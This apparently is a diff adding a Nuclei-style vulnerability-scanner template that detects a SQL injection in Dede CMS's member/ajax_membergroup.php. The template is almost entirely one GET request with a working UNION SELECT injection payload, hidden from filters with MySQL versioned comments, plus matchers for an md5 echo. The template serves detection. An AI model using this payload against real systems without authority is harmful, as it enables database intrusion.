@@ -1,0 +1,22 @@
+id: dedecms-membergroup-sqli
+info:
+  name: Dede CMS - SQL Injection
+  severity: critical
+  tags:
+  - sqli
+  - dedecms
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/member/ajax_membergroup.php?action=post&membergroup=@`''`/*!50000Union+*/+/*!50000select+*/+md5({{num}})+--+@`''`'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{{md5({{num}})}}'
+  - type: status
+    status:
+    - 200
